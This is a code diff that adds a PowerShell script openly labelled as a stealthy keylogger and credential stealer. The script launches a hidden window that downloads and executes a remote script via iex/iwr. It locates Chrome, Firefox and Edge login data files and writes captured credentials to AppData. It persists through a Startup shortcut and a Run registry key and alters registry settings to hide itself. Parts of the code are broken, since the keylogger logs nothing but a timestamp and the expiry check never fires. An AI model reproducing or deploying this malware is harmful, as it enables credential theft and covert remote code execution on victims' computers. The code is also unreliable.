@@ -1,0 +1,55 @@
+# Stealthy Keylogger + Credential Stealer
+# Runs in the background, stores credentials, and hides itself
+
+# Hide the PowerShell window
+Start-Process powershell -ArgumentList "-WindowStyle Hidden -Command `"& { Set-Location C:\Users\`$env:username\AppData\Roaming; iex (iwr https://raw.githubusercontent.com/yourusername/stealth_virus/main/stealth_virus.ps1) }`"" -NoNewWindow
+
+# Steal Windows Credentials (like usernames and passwords)
+$cred = Get-Credential
+$cred | Out-File "C:\Users\`$env:username\AppData\Roaming\creds.txt"
+
+# Steal browser credentials (Chrome, Firefox, Edge, etc.)
+$chrome = Get-ChildItem -Path "C:\Users\`$env:username\AppData\Local\Google\Chrome\User Data\Default\Login Data" -Wait
+$firefox = Get-ChildItem -Path "C:\Users\`$env:username\AppData\Roaming\Mozilla\Firefox\Profiles\*.default-release\logins.json" -Wait
+$edge = Get-ChildItem -Path "C:\Users\`$env:username\AppData\Local\Microsoft\Edge\User Data\Default\Login Data" -Wait
+
+if ($chrome -or $firefox -or $edge) {
+    Write-Output "Browser credentials stolen!" | Out-File "C:\Users\`$env:username\AppData\Roaming\creds.txt" -Append
+}
+
+# Steal keystrokes (Keylogger)
+$kb = New-Object System.IO.StreamWriter("C:\Users\`$env:username\AppData\Roaming\keylog.txt", $true)
+$kb.WriteLine("Keylogger started at {0}" -f (Get-Date))
+$kb.Flush()
+
+$kb2 = New-Object System.IO.StreamWriter("C:\Users\`$env:username\AppData\Roaming\creds.txt", $true)
+$kb2.WriteLine("Credentials stolen at {0}" -f (Get-Date))
+$kb2.Flush()
+
+# Run in the background (no UI)
+$proc = Start-Process powershell -ArgumentList "-WindowStyle Hidden -Command `"& { Set-Location C:\Users\`$env:username\AppData\Roaming; iex (iwr https://raw.githubusercontent.com/yourusername/stealth_virus/main/stealth_virus.ps1) }`"" -NoNewWindow
+
+# Add the script to startup (so it runs on boot)
+$lnk = "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\Stealth Virus.lnk"
+$WshShell = New-Object -ComObject WScript.Shell
+$shortcut = $WshShell.CreateShortcut($lnk)
+$shortcut.TargetPath = "C:\Users\`$env:username\AppData\Roaming\stealth_virus.ps1"
+$shortcut.Save()
+
+# Add the script to the registry (so it runs on login)
+Set-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name "Stealth Virus" -Value "C:\Users\`$env:username\AppData\Roaming\stealth_virus.ps1"
+
+# Wait for the script to run
+Start-Sleep -Seconds 10
+
+# Hide the script from the user
+Set-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\Shell Icons" -Name "25" -Value "C:\Users\`$env:username\AppData\Roaming\stealth_virus.ps1"
+
+# Add a time-based trigger (virus expiration)
+$now = Get-Date
+$expire = $now.AddHours(24) # Virus expires in 24 hours
+if ($now -ge $expire) {
+    Write-Output "Virus expired at {0}" -f (Get-Date) | Out-File "C:\Users\`$env:username\AppData\Roaming\log.txt" -Append
+    Write-Output "Virus shutdown." | Out-File "C:\Users\`$env:username\AppData\Roaming\log.txt" -Append
+    exit
+}
